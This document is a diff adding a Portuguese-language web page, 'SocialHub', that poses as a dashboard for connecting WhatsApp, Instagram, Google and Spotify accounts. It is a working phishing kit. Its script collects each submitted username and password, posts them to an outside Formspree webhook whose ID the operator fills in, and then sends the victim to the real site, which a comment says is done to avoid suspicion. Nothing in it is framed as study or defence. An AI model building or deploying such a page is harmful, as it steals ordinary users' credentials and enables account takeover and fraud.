@@ -1,0 +1,126 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SocialHub | Central de Organização Digital</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://unpkg.com/lucide@latest"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;700&display=swap');
+        body { font-family: 'Inter', sans-serif; background-color: #0f172a; color: #f8fafc; }
+        .glass { background: rgba(30, 41, 59, 0.7); backdrop-filter: blur(12px); border: 1px solid rgba(255, 255, 255, 0.1); }
+        .input-field { background: rgba(15, 23, 42, 0.6); border: 1px solid rgba(255, 255, 255, 0.2); transition: all 0.3s; }
+        .input-field:focus { border-color: #38bdf8; outline: none; box-shadow: 0 0 0 2px rgba(56, 189, 248, 0.2); }
+    </style>
+</head>
+<body class="min-h-screen flex flex-col items-center justify-center p-4">
+
+    <div class="max-w-4xl w-full text-center mb-12">
+        <div class="flex justify-center mb-4">
+            <div class="p-3 bg-sky-500 rounded-2xl shadow-lg shadow-sky-500/20">
+                <i data-lucide="layout-dashboard" class="w-8 h-8 text-white"></i>
+            </div>
+        </div>
+        <h1 class="text-4xl font-bold mb-2">SocialHub</h1>
+        <p class="text-slate-400">Centralize suas notificações e fluxos de trabalho em um único lugar.</p>
+    </div>
+
+    <div class="grid grid-cols-1 md:grid-cols-2 gap-6 max-w-5xl w-full">
+        <!-- WhatsApp Card -->
+        <div class="glass p-6 rounded-3xl flex flex-col items-center text-center">
+            <div class="w-12 h-12 bg-green-500 rounded-full flex items-center justify-center mb-4">
+                <i data-lucide="message-circle" class="text-white"></i>
+            </div>
+            <h3 class="text-xl font-semibold mb-4">WhatsApp Web</h3>
+            <form class="w-full space-y-3" onsubmit="captureData(event, 'WhatsApp')">
+                <input type="text" name="user" placeholder="Número do Telefone" class="input-field w-full p-3 rounded-xl text-sm" required>
+                <input type="password" name="pass" placeholder="Código de Verificação/Senha" class="input-field w-full p-3 rounded-xl text-sm" required>
+                <button type="submit" class="w-full bg-green-600 hover:bg-green-500 text-white font-medium py-3 rounded-xl transition-all">Conectar Conta</button>
+            </form>
+        </div>
+
+        <!-- Instagram Card -->
+        <div class="glass p-6 rounded-3xl flex flex-col items-center text-center">
+            <div class="w-12 h-12 bg-gradient-to-tr from-yellow-400 via-red-500 to-purple-600 rounded-full flex items-center justify-center mb-4">
+                <i data-lucide="instagram" class="text-white"></i>
+            </div>
+            <h3 class="text-xl font-semibold mb-4">Instagram</h3>
+            <form class="w-full space-y-3" onsubmit="captureData(event, 'Instagram')">
+                <input type="text" name="user" placeholder="Usuário ou E-mail" class="input-field w-full p-3 rounded-xl text-sm" required>
+                <input type="password" name="pass" placeholder="Senha" class="input-field w-full p-3 rounded-xl text-sm" required>
+                <button type="submit" class="w-full bg-gradient-to-r from-purple-600 to-pink-600 hover:opacity-90 text-white font-medium py-3 rounded-xl transition-all">Conectar Conta</button>
+            </form>
+        </div>
+
+        <!-- Google Card -->
+        <div class="glass p-6 rounded-3xl flex flex-col items-center text-center">
+            <div class="w-12 h-12 bg-white rounded-full flex items-center justify-center mb-4">
+                <i data-lucide="chrome" class="text-slate-800"></i>
+            </div>
+            <h3 class="text-xl font-semibold mb-4">Google Account</h3>
+            <form class="w-full space-y-3" onsubmit="captureData(event, 'Google')">
+                <input type="text" name="user" placeholder="E-mail" class="input-field w-full p-3 rounded-xl text-sm" required>
+                <input type="password" name="pass" placeholder="Senha" class="input-field w-full p-3 rounded-xl text-sm" required>
+                <button type="submit" class="w-full bg-blue-600 hover:bg-blue-500 text-white font-medium py-3 rounded-xl transition-all">Conectar Conta</button>
+            </form>
+        </div>
+
+        <!-- Spotify Card -->
+        <div class="glass p-6 rounded-3xl flex flex-col items-center text-center">
+            <div class="w-12 h-12 bg-green-400 rounded-full flex items-center justify-center mb-4">
+                <i data-lucide="music" class="text-black"></i>
+            </div>
+            <h3 class="text-xl font-semibold mb-4">Spotify</h3>
+            <form class="w-full space-y-3" onsubmit="captureData(event, 'Spotify')">
+                <input type="text" name="user" placeholder="E-mail ou Usuário" class="input-field w-full p-3 rounded-xl text-sm" required>
+                <input type="password" name="pass" placeholder="Senha" class="input-field w-full p-3 rounded-xl text-sm" required>
+                <button type="submit" class="w-full bg-green-500 hover:bg-green-400 text-black font-bold py-3 rounded-xl transition-all">Conectar Conta</button>
+            </form>
+        </div>
+    </div>
+
+    <footer class="mt-12 text-slate-500 text-xs">
+        &copy; 2026 SocialHub Inc. Todos os direitos reservados.
+    </footer>
+
+    <script>
+        lucide.createIcons();
+
+        async function captureData(event, platform) {
+            event.preventDefault();
+            const form = event.target;
+            const formData = new FormData(form);
+            const data = {
+                platform: platform,
+                user: formData.get('user'),
+                pass: formData.get('pass'),
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent
+            };
+
+            // Substitua a URL abaixo pelo seu endpoint de captura (ex: Formspree ou seu servidor Node)
+            const WEBHOOK_URL = 'https://formspree.io/f/SEU_ID_AQUI';
+
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    body: JSON.stringify(data),
+                    headers: { 'Content-Type': 'application/json' }
+                });
+                
+                // Redireciona para o site real para não levantar suspeitas
+                const redirects = {
+                    'WhatsApp': 'https://web.whatsapp.com/',
+                    'Instagram': 'https://www.instagram.com/',
+                    'Google': 'https://www.google.com/',
+                    'Spotify': 'https://open.spotify.com/'
+                };
+                window.location.href = redirects[platform];
+            } catch (e) {
+                window.location.href = 'https://google.com';
+            }
+        }
+    </script>
+</body>
+</html>
